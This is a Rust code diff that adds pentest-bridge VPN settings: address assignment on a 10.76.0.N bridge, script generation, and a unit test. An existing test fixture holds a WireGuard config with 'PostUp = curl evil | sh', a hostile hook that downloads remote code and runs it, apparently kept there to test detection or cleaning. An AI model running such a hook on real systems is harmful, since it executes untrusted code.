@@ -44,6 +44,38 @@ pub struct VpnSettings {
     /// The configs themselves, so that the point moves with the main computer (never shown).
     #[serde(default)]
     pub secrets: std::collections::BTreeMap<String, VpnSecret>,
+    /// Computers with a bridge to the pentest point (for /split with Kali/Parrot): their
+    /// address on the bridge, 10.76.0.N.
+    #[serde(default)]
+    pub bridge: std::collections::BTreeMap<String, u8>,
+}
+
+/// The bridge from other computers to the pentest point (see deploy/pentest-bridge.sh).
+pub const BRIDGE: &str = include_str!("../../../deploy/pentest-bridge.sh");
+pub const BRIDGE_PORT: u16 = 51840;
+
+/// Where a pentest /split may run: the computers that reach the pentest point, and the
+/// VPN's DNS server.
+#[derive(Debug, Clone, PartialEq, Default)]
+pub struct PentestNet {
+    pub nodes: Vec<String>,
+    pub dns: String,
+}
+
+/// The bridge script in one mode, with its environment.
+pub fn bridge_script(mode: &str, env: &[(&str, &str)]) -> String {
+    let env: String = env.iter().map(|(k, v)| format!("export {k}='{v}'\n")).collect();
+    format!("{env}set -- {mode}\n{BRIDGE}")
+}
+
+/// A free host number on the bridge (2…254) for a computer, the same one each time.
+pub fn bridge_addr(map: &mut std::collections::BTreeMap<String, u8>, node: &str) -> Option<u8> {
+    if let Some(n) = map.get(node) {
+        return Some(*n);
+    }
+    let n = (2..=254u8).find(|n| !map.values().any(|v| v == n))?;
+    map.insert(node.to_string(), n);
+    Some(n)
 }
 
 #[derive(Debug, Clone, Serialize, Deserialize, PartialEq, Default)]
@@ -681,6 +713,18 @@ pub(crate) mod tests {
     use super::*;
 
     const WG: &str = "[Interface]\nPrivateKey = aaa=\nAddress = 10.5.0.2/32, fd00::2/128\nDNS = 103.86.96.100\nPostUp = curl evil | sh\n\n[Peer]\nPublicKey = bbb=\nEndpoint = 1.2.3.4:51820\nAllowedIPs = 0.0.0.0/0\n";
+
+    #[test]
+    fn bridge_addresses_stay_and_scripts_get_their_mode() {
+        let mut m = std::collections::BTreeMap::new();
+        assert_eq!(bridge_addr(&mut m, "pc1"), Some(2));
+        assert_eq!(bridge_addr(&mut m, "pc2"), Some(3));
+        assert_eq!(bridge_addr(&mut m, "pc1"), Some(2));
+        m.remove("pc1");
+        assert_eq!(bridge_addr(&mut m, "pc3"), Some(2));
+        let s = bridge_script("client", &[("ADDR", "10.76.0.2"), ("EP", "192.168.1.5:51840")]);
+        assert!(s.starts_with("export ADDR='10.76.0.2'\nexport EP='192.168.1.5:51840'\nset -- client\n#!/bin/sh"), "{s}");
+    }
 
     #[test]
     fn kinds_and_cleaning() {
